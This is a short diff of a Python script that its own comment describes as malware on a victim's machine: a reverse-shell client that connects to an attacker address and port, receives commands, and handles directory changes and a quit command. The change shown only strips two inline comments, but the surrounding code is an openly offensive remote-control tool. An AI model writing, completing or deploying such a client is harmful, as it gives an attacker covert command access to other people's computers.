@@ -3,7 +3,7 @@ import subprocess
 import os
 
 # Client acts as the malware on the victim's machine
-ATTACKER_IP = "192.168.1.114"  # Replace with the attacker's IP address
+ATTACKER_IP = "192.168.1.114"
 ATTACKER_PORT = 1234
 
 with socket.socket() as soc:
@@ -13,7 +13,7 @@ with socket.socket() as soc:
             # Wait for a command from the attacker
             command = soc.recv(256).decode()
             if command.lower() == "q":
-                break  # Quit if the command is 'q'
+                break 
             if command[:2] == "cd" and len(command) > 2:
                 try:
                     os.chdir(command[3:])  # Change directory
